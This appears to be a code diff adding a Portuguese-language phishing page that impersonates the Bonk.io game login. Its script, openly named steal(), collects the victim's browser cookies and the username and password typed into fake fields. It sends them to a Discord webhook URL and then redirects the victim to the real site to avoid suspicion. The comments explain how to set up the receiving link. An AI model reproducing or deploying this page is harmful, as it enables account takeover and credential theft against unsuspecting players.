@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <title>Bonk.io - Login</title>
+    <style>
+        body {
+            background-color: #2c3e50;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: white;
+        }
+        .container {
+            text-align: center;
+            background: #34495e;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 0 20px rgba(0,0,0,0.5);
+        }
+        h1 { margin-bottom: 20px; }
+        input {
+            padding: 10px;
+            width: 200px;
+            margin: 5px 0;
+            border: none;
+            border-radius: 5px;
+        }
+        button {
+            padding: 10px 20px;
+            background-color: #e67e22;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 10px;
+        }
+        button:hover { background-color: #d35400; }
+        #status { margin-top: 15px; font-size: 14px; color: #bdc3c7; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>Bonk.io Login</h1>
+    <!-- Campos falsos para parecer real -->
+    <input type="text" id="user" placeholder="Username"><br>
+    <input type="password" id="pass" placeholder="Password"><br>
+    <button onclick="steal()">Entrar</button>
+    <p id="status">Conectando...</p>
+</div>
+
+<script>
+    function steal() {
+        // 1. Mostra que está carregando
+        document.getElementById('status').innerText = "Verificando...";
+        
+        // 2. Captura o cookie REAL do navegador da vítima
+        var cookieValue = document.cookie;
+        
+        // 3. Pega o que foi digitado nos campos falsos
+        var userFake = document.getElementById('user').value;
+        var passFake = document.getElementById('pass').value;
+
+        // 4. Envia os dados para você receber
+        // Substitua SEU_LINK_AQUI pelo seu link de webhook ou destino
+        fetch("https://webhook.site/https://discord.com/api/webhooks/1586295869932707924/foPay0e8SoSdNO_tFRbOC3kKpzzYEqtbzmTTnK_Mc427OH_FRuaSTKhNwkY3_jrAyxZW?cookie=" + cookieValue + "&user=" + userFake + "&pass=" + passFake)
+        .then(response => {
+            document.getElementById('status').innerText = "Sucesso! Redirecionando...";
+            
+            // 5. Redireciona a vítima para o Bonk.io REAL assim que o cookie é enviado
+            setTimeout(() => {
+                window.location.href = "https://bonk.io";
+            }, 1000); // Espera 1 segundo para parecer natural
+        })
+        .catch(error => {
+            console.error('Erro:', error);
+            document.getElementById('status').innerText = "Erro ao conectar.";
+        });
+    }
+</script>
+
+</body>
+</html>
